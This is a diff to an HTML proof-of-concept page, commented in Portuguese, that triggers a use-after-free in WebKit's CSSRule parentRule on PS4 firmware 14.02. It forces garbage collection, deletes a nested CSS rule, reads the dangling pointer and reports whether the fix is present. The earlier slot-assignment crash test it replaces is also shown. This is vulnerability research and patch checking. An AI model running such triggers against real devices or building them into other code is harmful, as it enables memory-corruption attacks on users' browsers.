@@ -1,67 +1,281 @@
 <!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>PoC 34f6384 — CSSRule parent-pointer UAF</title>
+</head>
 <body>
-<button id="run">Run</button>
-<pre id="out"></pre>
+<pre id="log"></pre>
 <script>
-function gc() {
-    function gcRec(n) {
-        if (n < 1)
-            return {};
-        var temp = {i: "ab" + i + (i / 100000)};
-        temp += "foo";
-        gcRec(n - 1);
+(function () {
+'use strict';
+
+/* ─── output ─── */
+var L = document.getElementById('log');
+function w(s)        { L.textContent += s + '\n'; }
+function ok(l, v)    { w('[OK]    ' + l + (v !== undefined ? '  ->  ' + v : '')); }
+function fail(l, v)  { w('[FAIL]  ' + l + (v !== undefined ? '  ->  ' + v : '')); }
+function info(l, v)  { w('[INFO]  ' + l + '  ->  ' + v); }
+function CRASH(l, e) { w('[CRASH] ' + l + '  ->  ' + e); }
+function sec(t)      { w('\n--- ' + t + ' ---'); }
+
+/* ═══════════════════════════════════════════════════════════
+   GC force via Float64Array + FinalizationRegistry
+   Aguarda exatamente o objeto-alvo ser coletado — nao
+   apenas qualquer objeto (diferenca critica vs WeakRef).
+
+   Por que FR aqui e nao so WeakRef:
+   O diagnostico provou que gc() recursivo + WeakRef nao
+   coleta JSCSSStyleRule (DOM wrapper) no FW 14.02.
+   FR monitora o wrapper exato e o pump continua ate que
+   aquele objeto especifico seja swept pelo GC.
+═══════════════════════════════════════════════════════════ */
+function waitForObjectGC(targetObj, msTimeout) {
+    return new Promise(function (resolve, reject) {
+        var done   = false;
+        var arrays = [];
+
+        var fr = new FinalizationRegistry(function () {
+            /* JSCSSStyleRule swept -> ~JSCSSStyleRule ran
+               -> Ref<CSSStyleRule> dropado -> ~CSSStyleRule() ran
+               -> (sem fix) m_parentRule dangling            */
+            if (!done) { done = true; resolve(); }
+        });
+
+        /* Registro fraco — nao impede GC.
+           Nula a ref forte IMEDIATAMENTE apos registro. */
+        fr.register(targetObj, null);
+        targetObj = null;
+
+        var timer = setTimeout(function () {
+            if (!done) { done = true; reject(new Error('timeout ' + (msTimeout || 10000) + 'ms')); }
+        }, msTimeout || 10000);
+
+        (function pump() {
+            if (done) { clearTimeout(timer); return; }
+            /* +640 KB por ciclo (~25ms) — calibrado para PS4 FW 14.02 */
+            for (var i = 0; i < 10; i++)
+                arrays.push(new Float64Array(8192));
+            setTimeout(pump, 25);
+        }());
+    });
+}
+
+/* ─── sanity check: Float64Array GC funciona no ambiente? ─── */
+function gcSanityCheck() {
+    return new Promise(function (resolve) {
+        var obj = { sanity: true };
+        var wr  = new WeakRef(obj);
+        var arr = [];
+        obj = null;
+        (function pump() {
+            for (var i = 0; i < 10; i++) arr.push(new Float64Array(8192));
+            if      (wr.deref() === undefined) resolve({ ok: true,  kb: arr.length * 64 });
+            else if (arr.length < 700)         setTimeout(pump, 25);
+            else                               resolve({ ok: false, kb: arr.length * 64 });
+        }());
+    });
+}
+
+/* ─── setup: cria estrutura de regra CSS aninhada ─── */
+function setupRule() {
+    var el    = document.createElement('style');
+    document.head.appendChild(el);
+    var sheet = el.sheet;
+    /* Regra com CSS nesting -> cria m_childRuleCSSOMWrappers em CSSStyleRule */
+    sheet.insertRule('.outer { color: red; & .nested { color: blue; } }', 0);
+    var outer  = sheet.cssRules[0];
+    /* outerRule.cssRules cria JSCSSRuleList temporario — nao e armazenado.
+       Guardamos apenas o nestedRule (mantem nested C++ vivo via Ref).     */
+    var nested = outer.cssRules[0];
+    return { el: el, sheet: sheet, outer: outer, nested: nested };
+}
+
+/* ─── verifica parentRule e classifica o resultado ─── */
+function checkParentRule(nested, label) {
+    /* 1a leitura: acessa m_parentRule diretamente */
+    var p1;
+    try { p1 = nested.parentRule; }
+    catch (e) { CRASH(label + '.parentRule (1a leitura)', e); return 'crash'; }
+
+    if (p1 === null) {
+        ok(label + ' === null', 'Fix 34f6384 PRESENTE: setParentRule(nullptr) chamado em ~CSSStyleRule');
+        return 'null';
     }
-    for (var i = 0; i < 10000; i++)
-        gcRec(10);
+    if (p1 === undefined) { info(label, 'undefined'); return 'undefined'; }
+
+    info(label + ' retornou ' + p1.constructor.name, '(outer vivo ou UAF silencioso)');
+
+    /* 2a leitura: acessa .cssText do parentRule retornado.
+       UAF silencioso pode crashar na 1a ou 2a leitura.    */
+    var ct;
+    try { ct = p1.cssText; }
+    catch (e2) { CRASH(label + '.cssText (2a leitura)', e2); return 'crash'; }
+
+    if (ct && ct.indexOf('.outer') !== -1) {
+        info(label + '.cssText', '"' + ct.slice(0, 60) + '"  ->  outer rule C++ ainda vivo');
+        return 'alive';
+    }
+
+    /* cssText retornou mas sem o conteudo esperado -> memoria reusada */
+    info(label + '.cssText inesperado', '"' + (ct || '').slice(0, 60) + '"  ->  possivel UAF silencioso');
+    return 'uaf-silent';
 }
 
-function setup(ghosts, pumps) {
-    const host = document.body.appendChild(document.createElement('div'));
-    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+/* ═══════════════════════════════════════════════════════════
+   PoC principal
+═══════════════════════════════════════════════════════════ */
+async function runPoC() {
 
-    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const otherSlot = shadowRoot.appendChild(document.createElement('slot'));
-    const noop = () => {};
-    shadowRoot.addEventListener('slotchange', noop);
-    targetSlot.addEventListener('slotchange', noop);
+    /* ── PRE-FLIGHT ── */
+    sec('PRE-FLIGHT: GC sanity (Float64Array + WeakRef)');
+    var san = await gcSanityCheck();
+    san.ok
+        ? ok('GC confirmado via WeakRef', san.kb + ' KB alocados')
+        : fail('WeakRef canary vivo mesmo com Float64Array', san.kb + ' KB alocados');
 
-    const childA = host.appendChild(document.createElement('span'));
-    const childB = host.appendChild(document.createElement('span'));
-    targetSlot.assign(childA);
-    otherSlot.assign(childB);
+    /* ── VERIFICACAO UNICA COM FR ── */
+    sec('FASE 1 — Setup: estrutura CSS aninhada');
 
-    for (let i = 0; i < ghosts; ++i)
-        shadowRoot.appendChild(document.createElement('slot')).remove();
+    var css = setupRule();
+    info('outer.cssText',  css.outer.cssText.slice(0, 70));
+    info('nested.cssText', css.nested.cssText);
+    info('parentRule pre-delete',
+         css.nested.parentRule ? css.nested.parentRule.constructor.name : 'null');
 
-    return { host, targetSlot, pumps };
+    sec('FASE 2 — deleteRule + drop do outer rule');
+
+    css.sheet.deleteRule(0);
+    ok('sheet.deleteRule(0)', 'cssRules.length pos-delete=' + css.sheet.cssRules.length);
+
+    info('parentRule imediato pos-delete',
+        (function () {
+            try { var p = css.nested.parentRule; return p ? p.constructor.name : 'null'; }
+            catch (e) { return 'EXCECAO: ' + e; }
+        }()));
+
+    /* Captura ref antes de nular — passa para FR antes de perder acesso */
+    var gcTarget = css.outer;
+    css.outer = null;         /* drop do ref JS: so a FR (fraca) monitora agora */
+
+    var gcProm  = waitForObjectGC(gcTarget, 15000);
+    gcTarget    = null;       /* nula nossa copia antes do await */
+
+    sec('FASE 3 — Float64Array GC force (aguarda FR do JSCSSStyleRule outer)');
+    w('[GC]   Aguardando ~CSSStyleRule() via FinalizationRegistry...');
+    w('[GC]   (FR dispara apos sweep do JSCSSStyleRule -> Ref<CSSStyleRule> dropado)');
+
+    try {
+        await gcProm;
+        ok('FinalizationRegistry: JSCSSStyleRule do outer coletado e swept');
+        w('[GC]   ~CSSStyleRule() executou. Verificando m_parentRule...');
+    } catch (e) {
+        fail('waitForObjectGC timeout', e.message);
+        w('[WARN] FR nao disparou — outer rule pode ainda estar vivo');
+        w('[WARN] Resultado desta fase sera inconclusivo (outer alive)');
+    }
+
+    sec('FASE 4 — Acesso ao parentRule pos-GC (ponto de UAF)');
+    w('');
+    w('  Sem fix 34f6384: ~CSSStyleRule NAO chamou setParentRule(nullptr)');
+    w('    -> nested.m_parentRule aponta para CSSStyleRule C++ freed');
+    w('    -> nested.parentRule le memoria liberada -> UAF/crash');
+    w('');
+    w('  Com fix 34f6384: ~CSSStyleRule chamou setParentRule(nullptr)');
+    w('    -> nested.m_parentRule == nullptr -> retorna null');
+    w('');
+
+    var r = checkParentRule(css.nested, 'nested.parentRule fase 4');
+
+    w('');
+    if      (r === 'crash')     { w('>>> BUG PRESENTE: crash confirma UAF em m_parentRule dangling <<<');
+                                  w('>>> Fix 34f6384 AUSENTE nesta FW <<<'); }
+    else if (r === 'null')      { w('>>> Fix 34f6384 PRESENTE: back-pointer limpo em ~CSSStyleRule <<<'); }
+    else if (r === 'alive')     { w('>>> outer rule ainda vivo: aumentar pressao ou timeout <<<'); }
+    else if (r === 'uaf-silent'){ w('>>> POSSIVEL UAF SILENCIOSO: cssText inesperado <<<'); }
+
+    /* ── STRESS LOOP ── */
+    sec('FASE 5 — Stress loop (20 iteracoes)');
+    w('[INFO] Cada iter: insertRule -> nested ref -> deleteRule -> FR GC -> parentRule');
+
+    var res = { crash: 0, null: 0, alive: 0, silent: 0, to: 0 };
+
+    for (var i = 0; i < 20; i++) {
+        var c;
+        try {
+            c = setupRule();
+
+            var t  = c.outer;
+            c.outer = null;
+
+            try { c.sheet.deleteRule(0); } catch (_) {}
+
+            var gp = waitForObjectGC(t, 6000);
+            t = null; /* nula antes do await */
+
+            try { await gp; }
+            catch (_) { res.to++; }
+
+            var ri = checkParentRule(c.nested, 'iter ' + i);
+
+            if      (ri === 'null')       res.null++;
+            else if (ri === 'crash')      res.crash++;
+            else if (ri === 'alive')      res.alive++;
+            else                          res.silent++;
+
+        } catch (eOut) {
+            res.crash++;
+            CRASH('iter ' + i + ' (outer exception)', eOut);
+        }
+
+        try {
+            if (c && c.el && c.el.parentNode) c.el.parentNode.removeChild(c.el);
+        } catch (_) {}
+
+        c = null;
+    }
+
+    sec('RESULTADO FINAL — Stress loop (20 iteracoes)');
+    info('crashes (UAF confirmado)',   res.crash);
+    info('parentRule null (fix presente)', res.null);
+    info('outer rule vivo (GC insuficiente)', res.alive);
+    info('UAF silencioso (cssText inesperado)', res.silent);
+    info('GC timeouts', res.to);
+
+    w('');
+    if (res.crash > 0) {
+        w('>>> BUG CONFIRMADO: ' + res.crash + '/20 crashes <<<');
+        w('>>> Fix 34f6384 AUSENTE: ~CSSStyleRule nao limpa m_childRuleCSSOMWrappers <<<');
+        w('>>> CWE-416 Use-After-Free em CSSRule::parentRule() <<<');
+    } else if (res.null >= 15) {
+        w('>>> Fix 34f6384 PRESENTE: ' + res.null + '/20 retornaram null <<<');
+    } else if (res.alive > 10) {
+        w('>>> outer rule sobreviveu ao GC em ' + res.alive + '/20 iters <<<');
+        w('>>> Aumentar timeout do waitForObjectGC (atualmente 6s/iter) <<<');
+    } else if (res.silent > 0) {
+        w('>>> ' + res.silent + '/20 com cssText inesperado <<<');
+        w('>>> Possivel UAF silencioso — memoria do outer rule reusada <<<');
+    } else if (res.to === 20) {
+        w('>>> TODOS os GC timeouts: DOM wrapper resiste ao Float64Array pressure <<<');
+        w('>>> Verificar se ha outras referencias mantendo o outer rule vivo <<<');
+    }
+
+    sec('FIM');
+    w('UA:   ' + navigator.userAgent);
+    w('Data: ' + new Date().toISOString());
 }
 
-function trigger({ host, targetSlot, pumps }) {
-    for (let i = 0; i < pumps; ++i)
-        targetSlot.assignedNodes();
+w('=== PoC: commit 34f6384 — GC UAF CSSRule parent-pointer ===');
+w('    Bug: ~CSSStyleRule nao limpa m_childRuleCSSOMWrappers back-pointers');
+w('    Fix: for (auto& w : m_childRuleCSSOMWrappers) w->setParentRule(nullptr)');
+w('    Target: PS4 FW 14.02 | AppleWebKit/605.1.15');
+w('');
 
-    targetSlot.assign(host.appendChild(document.createElement('span')));
-    host.remove();
-}
+runPoC().catch(function (e) {
+    w('[ERRO FATAL] ' + e + (e.stack ? '\n' + e.stack : ''));
+});
 
-document.getElementById('run').onclick = () => {
-    const out = document.getElementById('out');
-    out.textContent = 'running...\n';
-
-    const cases = [];
-    for (let ghosts = 20; ghosts <= 100; ghosts += 10)
-        for (let pumps = ghosts; pumps <= ghosts * 3; ++pumps)
-            cases.push(setup(ghosts, pumps));
-
-    gc();
-    gc();
-
-    document.body.offsetHeight;
-
-    for (const testCase of cases)
-        trigger(testCase);
-
-    out.textContent += 'This test passes if it does not crash.';
-};
+}());
 </script>
 </body>
+</html>
